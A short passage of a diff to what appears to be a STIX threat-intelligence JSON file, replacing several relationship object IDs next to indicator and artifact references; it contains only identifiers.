                 "indicator--39038b7e-387c-5c3d-a182-f8197330ef9a",
-                "relationship--f3cc9ca4-8d49-44eb-a10e-a45d551bbba0",
+                "relationship--2ab87423-221f-4f18-bb96-27b9f8241c9f",
                 "indicator--22ccbc46-6e55-597d-9991-40c242c1b66e",
-                "relationship--270c5959-6625-478d-91c6-62c8d45a59c2",
+                "relationship--6e0bd279-91ec-4bba-a12d-963dc37b69d6",
                 "indicator--28f2a12d-5f4c-5a83-8cae-f3ff2b5befd3",
-                "relationship--e2d1e8ab-552e-48fc-b03c-832fdb95a5fa",
+                "relationship--238f7612-ee0c-4d51-a8c3-611f4db19d70",
                 "indicator--2f072a79-f949-5083-95ee-420e529b37e6",
-                "relationship--3e3af793-e26a-4ba1-b513-0b035b536d4c",
+                "relationship--6a6b42c2-8fec-48ad-b311-c8aadaf8af36",
                 "artifact--02de3e90-a8b9-5d0b-bd85-926fe84e5206"
             ],
             "external_references": [
